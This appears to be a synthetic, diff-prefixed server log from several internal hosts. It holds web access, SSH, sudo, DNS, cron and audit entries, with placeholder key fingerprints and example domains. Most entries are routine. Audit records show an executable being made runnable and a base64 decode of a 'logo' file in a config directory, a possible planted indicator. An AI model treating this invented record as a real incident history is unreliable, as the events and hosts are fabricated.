+10.40.6.70 - - [24/Dec/2026:09:27:25 +0530] "GET / HTTP/1.1" 204 2990 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.3.116 - - [24/Dec/2026:09:28:03 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 204 2781 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 09:29:38 edge01 dnsmasq[611]: query[A] mail.example.org from 10.40.1.215
+10.40.0.9 - - [24/Dec/2026:09:30:07 +0530] "GET /status HTTP/1.1" 200 13289 "-" "kube-probe/1.31"
+Dec 24 09:30:44 edge01 sudo: ljoseph : TTY=pts/3 ; PWD=/home/ljoseph ; USER=root ; COMMAND=/usr/bin/df -h
+Dec 24 09:30:48 edge01 dnsmasq[611]: query[A] mail.example.org from 10.40.3.234
+10.40.4.102 - - [24/Dec/2026:09:33:30 +0530] "POST /api/v3/login HTTP/1.1" 304 15847 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:09:35:07 +0530] "GET /status HTTP/1.1" 200 14941 "-" "kube-probe/1.31"
+Dec 24 09:37:37 ci01 sshd[15035]: pam_unix(sshd:session): session closed for user ljoseph
+10.40.2.89 - - [24/Dec/2026:09:38:01 +0530] "GET / HTTP/1.1" 200 6212 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.2.45 - - [24/Dec/2026:09:38:12 +0530] "POST /api/v3/login HTTP/1.1" 200 19451 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 09:39:47 edge01 dnsmasq[611]: query[A] ntp.example.com from 10.40.1.217
+10.40.0.9 - - [24/Dec/2026:09:40:07 +0530] "GET /status HTTP/1.1" 200 5390 "-" "kube-probe/1.31"
+10.40.5.15 - - [24/Dec/2026:09:40:37 +0530] "POST /api/v3/login HTTP/1.1" 404 10565 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.4.56 - - [24/Dec/2026:09:42:33 +0530] "GET / HTTP/1.1" 200 5267 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.4.144 - - [24/Dec/2026:09:42:44 +0530] "POST /api/v3/login HTTP/1.1" 204 5918 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.4.53 - - [24/Dec/2026:09:44:28 +0530] "GET /static/bundle.js HTTP/1.1" 200 2555 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:09:45:07 +0530] "GET /status HTTP/1.1" 200 13941 "-" "kube-probe/1.31"
+Dec 24 09:45:38 api02 sshd[31301]: Accepted publickey for ljoseph from 10.40.9.28 port 41622 ssh2: ED25519 SHA256:dummy6138
+10.40.4.65 - - [24/Dec/2026:09:46:26 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 302 14765 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 09:49:38 api02 sshd[31301]: pam_unix(sshd:session): session closed for user ljoseph
+10.40.0.9 - - [24/Dec/2026:09:50:07 +0530] "GET /status HTTP/1.1" 200 17445 "-" "kube-probe/1.31"
+Dec 24 09:50:25 edge01 dnsmasq[611]: query[A] repo.example.com from 10.40.1.49
+10.40.5.206 - - [24/Dec/2026:09:50:44 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 302 4468 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.5.108 - - [24/Dec/2026:09:51:07 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 304 16332 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.210 - - [24/Dec/2026:09:51:24 +0530] "POST /api/v3/login HTTP/1.1" 204 9569 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:09:55:07 +0530] "GET /status HTTP/1.1" 200 13185 "-" "kube-probe/1.31"
+10.40.1.54 - - [24/Dec/2026:09:56:40 +0530] "GET / HTTP/1.1" 200 16132 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:00:07 +0530] "GET /status HTTP/1.1" 200 1483 "-" "kube-probe/1.31"
+10.40.6.127 - - [24/Dec/2026:10:00:13 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 304 382 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 10:00:29 ci01 sshd[31336]: Accepted publickey for nkhan from 10.40.9.17 port 52704 ssh2: ED25519 SHA256:dummy2230
+Dec 24 10:01:37 edge01 dnsmasq[611]: query[A] ntp.example.com from 10.40.2.167
+Dec 24 10:01:59 ci01 sudo: nkhan : TTY=pts/2 ; PWD=/home/nkhan ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec 24 10:02:01 edge01 dnsmasq[611]: query[A] api.example.net from 10.40.4.222
+10.40.5.237 - - [24/Dec/2026:10:02:01 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 401 14684 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.5.108 - - [24/Dec/2026:10:04:43 +0530] "GET /app/home HTTP/1.1" 200 14264 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:05:07 +0530] "GET /status HTTP/1.1" 200 5870 "-" "kube-probe/1.31"
+Dec 24 10:06:40 edge01 dnsmasq[611]: query[A] ntp.example.com from 10.40.2.199
+10.40.4.161 - - [24/Dec/2026:10:09:01 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 200 15052 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:10:07 +0530] "GET /status HTTP/1.1" 200 6356 "-" "kube-probe/1.31"
+10.40.5.193 - - [24/Dec/2026:10:13:31 +0530] "GET / HTTP/1.1" 200 19633 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.4.231 - - [24/Dec/2026:10:14:00 +0530] "GET /app/home HTTP/1.1" 204 14065 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:15:07 +0530] "GET /status HTTP/1.1" 200 2693 "-" "kube-probe/1.31"
+10.40.2.128 - - [24/Dec/2026:10:15:45 +0530] "GET /static/bundle.js HTTP/1.1" 304 19411 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.3.146 - - [24/Dec/2026:10:16:33 +0530] "GET /app/home HTTP/1.1" 200 10499 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 10:17:01 edge01 CRON[4166]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 10:17:01 api02 CRON[27140]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 10:17:01 ci01 CRON[28565]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 10:17:01 files01 CRON[7469]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.40.5.122 - - [24/Dec/2026:10:19:33 +0530] "GET /app/home HTTP/1.1" 302 6514 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:20:07 +0530] "GET /status HTTP/1.1" 200 4829 "-" "kube-probe/1.31"
+Dec 24 10:21:20 edge01 dnsmasq[611]: query[A] mail.example.org from 10.40.1.244
+10.40.5.30 - - [24/Dec/2026:10:22:43 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 404 8525 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:25:07 +0530] "GET /status HTTP/1.1" 200 19162 "-" "kube-probe/1.31"
+10.40.6.100 - - [24/Dec/2026:10:27:00 +0530] "GET /static/bundle.js HTTP/1.1" 200 9456 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:30:07 +0530] "GET /status HTTP/1.1" 200 10200 "-" "kube-probe/1.31"
+10.40.4.218 - - [24/Dec/2026:10:31:20 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 404 10875 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 10:31:24 files01 sshd[18383]: Accepted publickey for nkhan from 10.40.9.19 port 59630 ssh2: ED25519 SHA256:dummy1385
+10.40.4.68 - - [24/Dec/2026:10:31:46 +0530] "GET /static/bundle.js HTTP/1.1" 401 16605 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 10:31:59 api02 sshd[19625]: Accepted publickey for vsharma from 10.40.9.13 port 59940 ssh2: ED25519 SHA256:dummy2123
+Dec 24 10:32:29 ci01 sshd[31336]: pam_unix(sshd:session): session closed for user nkhan
+Dec 24 10:32:45 files01 sudo: nkhan : TTY=pts/0 ; PWD=/home/nkhan ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+10.40.5.45 - - [24/Dec/2026:10:33:44 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 404 13010 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 10:33:59 api02 sshd[19625]: pam_unix(sshd:session): session closed for user vsharma
+10.40.0.9 - - [24/Dec/2026:10:35:07 +0530] "GET /status HTTP/1.1" 200 12712 "-" "kube-probe/1.31"
+Dec 24 10:37:34 edge01 dnsmasq[611]: query[A] repo.example.com from 10.40.2.162
+10.40.6.225 - - [24/Dec/2026:10:38:56 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 404 5376 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:40:07 +0530] "GET /status HTTP/1.1" 200 7596 "-" "kube-probe/1.31"
+10.40.0.9 - - [24/Dec/2026:10:45:07 +0530] "GET /status HTTP/1.1" 200 17771 "-" "kube-probe/1.31"
+10.40.2.107 - - [24/Dec/2026:10:47:35 +0530] "POST /api/v3/login HTTP/1.1" 200 10889 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:10:50:07 +0530] "GET /status HTTP/1.1" 200 11619 "-" "kube-probe/1.31"
+10.40.2.10 - - [24/Dec/2026:10:50:15 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 200 201 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 10:54:34 files01 sudo: ljoseph : TTY=pts/0 ; PWD=/home/ljoseph ; USER=root ; COMMAND=/usr/bin/df -h
+10.40.0.9 - - [24/Dec/2026:10:55:07 +0530] "GET /status HTTP/1.1" 200 19070 "-" "kube-probe/1.31"
+10.40.5.187 - - [24/Dec/2026:10:56:25 +0530] "GET / HTTP/1.1" 200 3619 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 10:59:24 files01 sshd[18383]: pam_unix(sshd:session): session closed for user nkhan
+10.40.0.9 - - [24/Dec/2026:11:00:07 +0530] "GET /status HTTP/1.1" 200 175 "-" "kube-probe/1.31"
+10.40.3.19 - - [24/Dec/2026:11:00:20 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 200 12688 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 11:00:22 files01 sudo: vsharma : TTY=pts/2 ; PWD=/home/vsharma ; USER=root ; COMMAND=/usr/bin/df -h
+node=api02 type=SYSCALL msg=audit(1798090320.000:71004): arch=c000003e syscall=59 success=yes exit=0 ppid=15140 pid=15147 auid=2001 uid=0 gid=0 euid=0 tty=(none) comm="chmod" exe="/usr/bin/chmod" key="exec"
+node=api02 type=EXECVE msg=audit(1798090320.000:71004): argc=3 a0="chmod" a1="+x" a2="/opt/app/bin/start.sh"
+10.40.3.123 - - [24/Dec/2026:11:02:50 +0530] "GET /app/home HTTP/1.1" 404 3211 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:11:05:07 +0530] "GET /status HTTP/1.1" 200 11303 "-" "kube-probe/1.31"
+10.40.2.95 - - [24/Dec/2026:11:05:54 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 404 1956 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 11:06:13 edge01 dnsmasq[611]: query[A] ntp.example.com from 10.40.6.187
+10.40.0.9 - - [24/Dec/2026:11:10:07 +0530] "GET /status HTTP/1.1" 200 12328 "-" "kube-probe/1.31"
+10.40.3.52 - - [24/Dec/2026:11:11:31 +0530] "POST /api/v3/login HTTP/1.1" 302 14590 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 11:13:05 edge01 dnsmasq[611]: query[A] ntp.example.com from 10.40.6.178
+10.40.5.145 - - [24/Dec/2026:11:13:24 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 404 17027 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:11:15:07 +0530] "GET /status HTTP/1.1" 200 3606 "-" "kube-probe/1.31"
+Dec 24 11:15:42 edge01 dnsmasq[611]: query[A] ntp.example.com from 10.40.2.107
+Dec 24 11:17:01 edge01 CRON[22474]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 11:17:01 api02 CRON[24544]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 11:17:01 ci01 CRON[12183]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 11:17:01 files01 CRON[24830]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.40.0.9 - - [24/Dec/2026:11:20:07 +0530] "GET /status HTTP/1.1" 200 2538 "-" "kube-probe/1.31"
+Dec 24 11:22:20 api02 sshd[9881]: Accepted publickey for vsharma from 10.40.9.26 port 59071 ssh2: ED25519 SHA256:dummy4429
+10.40.0.9 - - [24/Dec/2026:11:25:07 +0530] "GET /status HTTP/1.1" 200 9715 "-" "kube-probe/1.31"
+Dec 24 11:26:44 files01 sudo: vsharma : TTY=pts/1 ; PWD=/home/vsharma ; USER=root ; COMMAND=/usr/bin/df -h
+10.40.0.9 - - [24/Dec/2026:11:30:07 +0530] "GET /status HTTP/1.1" 200 8448 "-" "kube-probe/1.31"
+Dec 24 11:34:44 edge01 dnsmasq[611]: query[A] mail.example.org from 10.40.6.92
+10.40.0.9 - - [24/Dec/2026:11:35:07 +0530] "GET /status HTTP/1.1" 200 12676 "-" "kube-probe/1.31"
+Dec 24 11:35:13 api02 sshd[15081]: Accepted publickey for vsharma from 10.40.9.13 port 48308 ssh2: ED25519 SHA256:dummy4283
+Dec 24 11:35:20 api02 sshd[9881]: pam_unix(sshd:session): session closed for user vsharma
+10.40.4.46 - - [24/Dec/2026:11:36:23 +0530] "GET / HTTP/1.1" 200 1455 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.2.187 - - [24/Dec/2026:11:36:41 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 404 6389 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.5.75 - - [24/Dec/2026:11:37:19 +0530] "GET /static/bundle.js HTTP/1.1" 200 6738 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 11:37:22 api02 sshd[3661]: Accepted publickey for ljoseph from 10.40.9.18 port 56461 ssh2: ED25519 SHA256:dummy8493
+10.40.1.161 - - [24/Dec/2026:11:39:37 +0530] "GET /kb/how-to-configure-localhost HTTP/1.1" 200 17786 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:11:40:07 +0530] "GET /status HTTP/1.1" 200 16873 "-" "kube-probe/1.31"
+10.40.6.13 - - [24/Dec/2026:11:41:49 +0530] "POST /api/v3/login HTTP/1.1" 304 3537 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.4.63 - - [24/Dec/2026:11:43:07 +0530] "GET /app/home HTTP/1.1" 404 9256 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.5.65 - - [24/Dec/2026:11:44:09 +0530] "GET /static/bundle.js HTTP/1.1" 200 13956 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 11:44:56 files01 sshd[27942]: Accepted publickey for ljoseph from 10.40.9.18 port 42982 ssh2: ED25519 SHA256:dummy1532
+10.40.0.9 - - [24/Dec/2026:11:45:07 +0530] "GET /status HTTP/1.1" 200 15175 "-" "kube-probe/1.31"
+Dec 24 11:45:25 edge01 dnsmasq[611]: query[A] repo.example.com from 10.40.6.203
+10.40.0.9 - - [24/Dec/2026:11:50:07 +0530] "GET /status HTTP/1.1" 200 4986 "-" "kube-probe/1.31"
+Dec 24 11:50:25 files01 sshd[14826]: Accepted publickey for vsharma from 10.40.9.18 port 55046 ssh2: ED25519 SHA256:dummy2793
+10.40.3.54 - - [24/Dec/2026:11:51:44 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 401 17511 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.4.241 - - [24/Dec/2026:11:52:41 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 404 10065 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.3.189 - - [24/Dec/2026:11:52:45 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 200 4936 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:11:55:07 +0530] "GET /status HTTP/1.1" 200 19333 "-" "kube-probe/1.31"
+Dec 24 11:55:42 edge01 sshd[7453]: Accepted publickey for vsharma from 10.40.9.24 port 49644 ssh2: ED25519 SHA256:dummy2663
+10.40.3.111 - - [24/Dec/2026:11:59:26 +0530] "GET / HTTP/1.1" 200 15995 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.179 - - [24/Dec/2026:11:59:31 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 401 6739 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:12:00:07 +0530] "GET /status HTTP/1.1" 200 9475 "-" "kube-probe/1.31"
+Dec 24 12:01:42 edge01 sshd[7453]: pam_unix(sshd:session): session closed for user vsharma
+10.40.2.61 - - [24/Dec/2026:12:02:33 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 304 14017 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:04:22 api02 sshd[3661]: pam_unix(sshd:session): session closed for user ljoseph
+10.40.4.169 - - [24/Dec/2026:12:04:37 +0530] "POST /api/v3/login HTTP/1.1" 302 18956 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:12:05:07 +0530] "GET /status HTTP/1.1" 200 10623 "-" "kube-probe/1.31"
+10.40.1.29 - - [24/Dec/2026:12:05:43 +0530] "GET / HTTP/1.1" 404 11183 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:05:56 edge01 dnsmasq[611]: query[A] api.example.net from 10.40.1.16
+10.40.6.215 - - [24/Dec/2026:12:06:19 +0530] "GET /static/bundle.js HTTP/1.1" 204 4688 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.89 - - [24/Dec/2026:12:09:18 +0530] "GET /static/bundle.js HTTP/1.1" 200 11453 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.3.76 - - [24/Dec/2026:12:09:26 +0530] "GET /app/home HTTP/1.1" 302 2876 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:09:44 api02 sudo: vsharma : TTY=pts/2 ; PWD=/home/vsharma ; USER=root ; COMMAND=/usr/bin/less /var/log/nginx/error.log
+10.40.0.9 - - [24/Dec/2026:12:10:07 +0530] "GET /status HTTP/1.1" 200 8769 "-" "kube-probe/1.31"
+10.40.1.123 - - [24/Dec/2026:12:11:22 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 304 3779 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:11:25 files01 sshd[14826]: pam_unix(sshd:session): session closed for user vsharma
+Dec 24 12:12:13 api02 sshd[15081]: pam_unix(sshd:session): session closed for user vsharma
+Dec 24 12:14:25 files01 sshd[25862]: Accepted publickey for nkhan from 10.40.9.26 port 46128 ssh2: ED25519 SHA256:dummy3028
+10.40.3.108 - - [24/Dec/2026:12:14:26 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 302 9633 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:12:15:07 +0530] "GET /status HTTP/1.1" 200 4578 "-" "kube-probe/1.31"
+10.40.2.198 - - [24/Dec/2026:12:16:46 +0530] "GET /static/bundle.js HTTP/1.1" 200 830 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:17:01 edge01 CRON[12251]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 12:17:01 api02 CRON[3998]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 12:17:01 ci01 CRON[8163]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 12:17:01 files01 CRON[5404]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 24 12:18:53 ci01 sudo: nkhan : TTY=pts/1 ; PWD=/home/nkhan ; USER=root ; COMMAND=/usr/bin/df -h
+10.40.0.9 - - [24/Dec/2026:12:20:07 +0530] "GET /status HTTP/1.1" 200 9011 "-" "kube-probe/1.31"
+10.40.6.72 - - [24/Dec/2026:12:23:58 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 302 8652 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:24:56 files01 sshd[27942]: pam_unix(sshd:session): session closed for user ljoseph
+10.40.0.9 - - [24/Dec/2026:12:25:07 +0530] "GET /status HTTP/1.1" 200 3594 "-" "kube-probe/1.31"
+Dec 24 12:27:37 ci01 sudo: ljoseph : TTY=pts/0 ; PWD=/home/ljoseph ; USER=root ; COMMAND=/usr/bin/docker ps
+10.40.2.77 - - [24/Dec/2026:12:27:48 +0530] "GET /app/home HTTP/1.1" 401 1091 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.1.213 - - [24/Dec/2026:12:28:36 +0530] "GET /static/bundle.js HTTP/1.1" 200 14786 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+node=api02 type=SYSCALL msg=audit(1798095600.000:71005): arch=c000003e syscall=59 success=yes exit=0 ppid=29491 pid=29498 auid=2001 uid=2001 gid=2001 euid=2001 tty=(none) comm="base64" exe="/usr/bin/base64" key="exec"
+node=api02 type=EXECVE msg=audit(1798095600.000:71005): argc=3 a0="base64" a1="-d" a2="/opt/app/conf/logo.b64"
+10.40.0.9 - - [24/Dec/2026:12:30:07 +0530] "GET /status HTTP/1.1" 200 6498 "-" "kube-probe/1.31"
+10.40.2.197 - - [24/Dec/2026:12:31:51 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 304 14633 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:32:57 edge01 dnsmasq[611]: query[A] repo.example.com from 10.40.1.130
+Dec 24 12:34:25 files01 sshd[25862]: pam_unix(sshd:session): session closed for user nkhan
+10.40.0.9 - - [24/Dec/2026:12:35:07 +0530] "GET /status HTTP/1.1" 200 5415 "-" "kube-probe/1.31"
+10.40.0.9 - - [24/Dec/2026:12:40:07 +0530] "GET /status HTTP/1.1" 200 8530 "-" "kube-probe/1.31"
+10.40.2.218 - - [24/Dec/2026:12:40:55 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 200 16327 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.124 - - [24/Dec/2026:12:41:42 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 302 12209 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.198 - - [24/Dec/2026:12:42:00 +0530] "POST /api/v3/login HTTP/1.1" 200 11890 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.30 - - [24/Dec/2026:12:44:19 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 404 16534 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.163 - - [24/Dec/2026:12:45:03 +0530] "GET / HTTP/1.1" 302 4754 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:12:45:07 +0530] "GET /status HTTP/1.1" 200 13163 "-" "kube-probe/1.31"
+Dec 24 12:45:28 edge01 dnsmasq[611]: query[A] api.example.net from 10.40.2.94
+Dec 24 12:46:07 files01 sshd[22788]: Accepted publickey for nkhan from 10.40.9.22 port 44882 ssh2: ED25519 SHA256:dummy7551
+Dec 24 12:46:44 edge01 sudo: ljoseph : TTY=pts/1 ; PWD=/home/ljoseph ; USER=root ; COMMAND=/usr/bin/less /var/log/nginx/error.log
+Dec 24 12:47:07 files01 sshd[22788]: pam_unix(sshd:session): session closed for user nkhan
+Dec 24 12:47:54 edge01 dnsmasq[611]: query[A] mail.example.org from 10.40.3.24
+Dec 24 12:49:24 edge01 dnsmasq[611]: query[A] mail.example.org from 10.40.1.79
+Dec 24 12:49:44 files01 sudo: ljoseph : TTY=pts/2 ; PWD=/home/ljoseph ; USER=root ; COMMAND=/usr/bin/df -h
+10.40.0.9 - - [24/Dec/2026:12:50:07 +0530] "GET /status HTTP/1.1" 200 13864 "-" "kube-probe/1.31"
+Dec 24 12:53:33 ci01 sshd[13556]: Accepted publickey for vsharma from 10.40.9.11 port 57998 ssh2: ED25519 SHA256:dummy6919
+Dec 24 12:53:56 edge01 dnsmasq[611]: query[A] repo.example.com from 10.40.5.165
+10.40.0.9 - - [24/Dec/2026:12:55:07 +0530] "GET /status HTTP/1.1" 200 4648 "-" "kube-probe/1.31"
+Dec 24 12:56:01 api02 sshd[16665]: Accepted publickey for nkhan from 10.40.9.21 port 44966 ssh2: ED25519 SHA256:dummy7208
+10.40.2.122 - - [24/Dec/2026:12:58:53 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 200 5710 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.5.242 - - [24/Dec/2026:12:59:52 +0530] "GET /app/home HTTP/1.1" 200 5056 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 12:59:57 edge01 sudo: nkhan : TTY=pts/2 ; PWD=/home/nkhan ; USER=root ; COMMAND=/usr/bin/df -h
+10.40.0.9 - - [24/Dec/2026:13:00:07 +0530] "GET /status HTTP/1.1" 200 10935 "-" "kube-probe/1.31"
+10.40.3.96 - - [24/Dec/2026:13:00:36 +0530] "POST /api/v3/login HTTP/1.1" 204 855 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.111 - - [24/Dec/2026:13:02:31 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 200 2374 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.4.142 - - [24/Dec/2026:13:02:36 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 304 3665 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 13:04:19 edge01 dnsmasq[611]: query[A] mail.example.org from 10.40.5.19
+10.40.0.9 - - [24/Dec/2026:13:05:07 +0530] "GET /status HTTP/1.1" 200 540 "-" "kube-probe/1.31"
+Dec 24 13:06:01 api02 sshd[16665]: pam_unix(sshd:session): session closed for user nkhan
+Dec 24 13:06:25 edge01 sshd[21903]: Accepted publickey for ljoseph from 10.40.9.17 port 54694 ssh2: ED25519 SHA256:dummy9312
+10.40.6.215 - - [24/Dec/2026:13:07:07 +0530] "POST /api/v3/login HTTP/1.1" 200 12623 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:13:10:07 +0530] "GET /status HTTP/1.1" 200 4744 "-" "kube-probe/1.31"
